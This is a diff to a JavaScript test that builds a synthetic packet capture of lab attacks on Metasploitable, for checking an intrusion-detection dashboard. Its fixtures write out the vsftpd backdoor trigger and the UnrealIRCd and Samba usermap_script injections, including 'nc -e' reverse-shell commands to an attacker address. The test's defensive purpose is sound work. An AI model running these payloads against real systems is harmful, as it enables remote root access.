@@ -8,30 +8,37 @@ const { analyze } = require('./analyze.js');
 const KALI = [192, 168, 226, 128], META = [192, 168, 226, 129], HOST = [192, 168, 226, 1];
 const FIN = 1, SYN = 2, RST = 4, PSH = 8, ACK = 16;
 const u16 = (n) => [n >> 8 & 255, n & 255];
+const u32 = (n) => [n >>> 24 & 255, n >>> 16 & 255, n >>> 8 & 255, n & 255];
 const raw = (d) => (typeof d === 'string' ? [...Buffer.from(d, 'latin1')] : [...d]);
 const pad = (f) => (f.length < 60 ? Buffer.concat([f, Buffer.alloc(60 - f.length)]) : f); // Ethernet minimum frame
 
 const MAC_A = [0, 0x0c, 0x29, 0, 0, 1], MAC_B = [0, 0x0c, 0x29, 0, 0, 2];
 const frame = (src, dst, proto, l4) =>
   pad(Buffer.from([...MAC_B, ...MAC_A, 0x08, 0x00, 0x45, 0, ...u16(20 + l4.length), 0, 0, 0x40, 0, 64, proto, 0, 0, ...src, ...dst, ...l4]));
-const tcp = (src, sp, dst, dp, flags, data = '') =>
-  frame(src, dst, 6, [...u16(sp), ...u16(dp), 0, 0, 0, 0, 0, 0, 0, 0, 0x50, flags, 0xff, 0xff, 0, 0, 0, 0, ...raw(data)]);
+const tcp = (src, sp, dst, dp, flags, data = '', seq = 0, ack = 0) =>
+  frame(src, dst, 6, [...u16(sp), ...u16(dp), ...u32(seq), ...u32(ack), 0x50, flags, 0xff, 0xff, 0, 0, 0, 0, ...raw(data)]);
 const udp = (src, sp, dst, dp, data) => frame(src, dst, 17, [...u16(sp), ...u16(dp), ...u16(8 + data.length), 0, 0, ...raw(data)]);
 
 const pkts = [];
 let t = 1764400000;
 const add = (buf, dt = 0.01) => { t += dt; pkts.push({ t, buf }); };
-function session(c, cp, s, sp, exchange) { // exchange: [[clientToServer, data], ...]
-  add(tcp(c, cp, s, sp, SYN)); add(tcp(s, sp, c, cp, SYN | ACK)); add(tcp(c, cp, s, sp, ACK));
-  for (const [up, data] of exchange) add(up ? tcp(c, cp, s, sp, PSH | ACK, data) : tcp(s, sp, c, cp, PSH | ACK, data));
-  add(tcp(c, cp, s, sp, FIN | ACK)); add(tcp(s, sp, c, cp, FIN | ACK));
+// exchange: [[clientToServer, data], ...]. Real seq/ack numbers, so IDS stream engines (Suricata) accept the sessions.
+function session(c, cp, s, sp, exchange) {
+  let cs = 1000, ss = 5000;
+  add(tcp(c, cp, s, sp, SYN, '', cs++)); add(tcp(s, sp, c, cp, SYN | ACK, '', ss++, cs)); add(tcp(c, cp, s, sp, ACK, '', cs, ss));
+  for (const [up, data] of exchange) {
+    if (up) { add(tcp(c, cp, s, sp, PSH | ACK, data, cs, ss)); cs += raw(data).length; }
+    else { add(tcp(s, sp, c, cp, PSH | ACK, data, ss, cs)); ss += raw(data).length; }
+  }
+  add(tcp(c, cp, s, sp, FIN | ACK, '', cs++, ss)); add(tcp(s, sp, c, cp, FIN | ACK, '', ss++, cs)); add(tcp(c, cp, s, sp, ACK, '', cs, ss));
 }
 
 // Recon: SYN scan of 30 ports; the Metasploitable services answer, the rest refuse.
 const OPEN = [21, 22, 23, 25, 80, 139, 445, 3306, 6667, 8180];
 for (const port of [...Array(20).keys()].map((i) => i + 1).concat(OPEN)) {
-  add(tcp(KALI, 40000, META, port, SYN), 0.001);
-  add(tcp(META, port, KALI, 40000, OPEN.includes(port) ? SYN | ACK : RST | ACK), 0.001);
+  const open = OPEN.includes(port);
+  add(tcp(KALI, 40000, META, port, SYN, '', 1000), 0.001);
+  add(tcp(META, port, KALI, 40000, open ? SYN | ACK : RST | ACK, '', open ? 5000 : 0, 1001), 0.001);
 }
 // Lab 01: vsftpd backdoor trigger, then the root shell it opens on 6200.
 session(KALI, 41000, META, 21, [[0, '220 (vsFTPd 2.3.4)\r\n'], [1, 'USER hacker:)\r\n'], [0, '331 Please specify the password.\r\n'], [1, 'PASS anything\r\n']]);
@@ -39,8 +46,9 @@ session(KALI, 41001, META, 6200, [[1, 'id\n'], [0, 'uid=0(root) gid=0(root)\n'],
 // Lab 02: UnrealIRCd backdoor, then the reverse shell from the target back to Kali:4444.
 session(KALI, 41002, META, 6667, [[1, 'AB; nc -e /bin/bash 192.168.226.128 4444\n']]);
 session(META, 38591, KALI, 4444, [[0, 'id\n'], [1, 'uid=0(root) gid=0(root)\n']]);
-// Lab 03: Samba usermap_script, the injected username in a UTF-16LE SMB session setup.
-session(KALI, 41003, META, 445, [[1, [0xff, 0x53, 0x4d, 0x42, 0x73, ...Buffer.from('/=`nohup nc -e /bin/sh 192.168.226.128 4444`', 'utf16le')]]]);
+// Lab 03: Samba usermap_script, the injected username in an SMB session setup (ASCII, as Metasploit sends it).
+const SMB_SETUP = [0xff, 0x53, 0x4d, 0x42, 0x73];
+session(KALI, 41003, META, 445, [[1, [...SMB_SETUP, ...Buffer.from('/=`nohup nc -e /bin/sh 192.168.226.128 4444`\0', 'latin1')]]]);
 // Background: DNS, ARP, ping, telnet login, and HTTP carrying markup the dashboard must escape.
 add(udp(KALI, 53000, HOST, 53, 'example query'));
 add(pad(Buffer.from([255, 255, 255, 255, 255, 255, ...MAC_A, 0x08, 0x06, 0, 1, 0x08, 0, 6, 4, 0, 1, ...MAC_A, ...KALI, 0, 0, 0, 0, 0, 0, ...META])));
@@ -96,5 +104,10 @@ assert.deepStrictEqual(results[0].alerts.map((a) => a.id), results[1].alerts.map
 assert(Math.abs(results[0].start - results[1].start) < 1e-5);
 assert.throws(() => analyze(Buffer.from('definitely not a capture file')), /Not a pcap/);
 
-if (process.argv[2]) fs.writeFileSync(process.argv[2], pcap(pkts));
+// Exploiting Samba by hand with smbclient sends the username as UTF-16LE; the dashboard must catch that too.
+const sample = pkts.splice(0);
+session(KALI, 41006, META, 139, [[1, [...SMB_SETUP, ...Buffer.from('/=`nohup id`', 'utf16le')]]]);
+assert(analyze(pcap(pkts)).alerts.some((a) => a.id === 'samba'), 'UTF-16LE Samba username not detected');
+
+if (process.argv[2]) fs.writeFileSync(process.argv[2], pcap(sample));
 console.log(`ok: ${results[0].packets} packets, ${results[0].alerts.length} alerts`);
